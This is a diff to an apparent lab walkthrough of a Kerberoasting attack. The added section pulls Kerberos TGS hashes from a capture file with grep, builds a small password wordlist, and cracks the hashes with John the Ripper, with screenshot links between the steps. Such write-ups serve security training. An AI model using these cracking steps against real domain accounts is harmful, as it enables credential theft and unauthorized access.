@@ -114,11 +114,38 @@ net stop w32time
 net start w32time
 w32tm /resync /force
 ```
+* Correct Hashes
+<img width="575" height="278" alt="image" src="https://github.com/user-attachments/assets/220653d8-e774-4e45-8234-ebbff79ed806" />
+
+***
 
 
+### Cracking the Hashes
+* Making the hashes readable
+```
+grep -oP '\$krb5tgs\$.*' /tmp/tgs.txt > /tmp/hashes.txt
+```
+<img width="471" height="370" alt="image" src="https://github.com/user-attachments/assets/86c3dd98-6b2c-4419-952b-0318b19af606" />
 
+*** 
 
+* Create pass.txt
+```
+cat > /tmp/pass.txt << 'EOF'
+sunshine1!
+chocolate1!
+trustno1!
+EOF
+```
+* On Kali, run john against the hash files.
+```
+john --wordlist=/tmp/pass.txt --format=krb5tgs /tmp/hashes.txt
+john --show --format=krb5tgs /tmp/hashes.txt
+```
 
+<img width="316" height="80" alt="image" src="https://github.com/user-attachments/assets/07a88fa0-c772-4714-a388-63834c21c644" />
+
+***
 
 
 
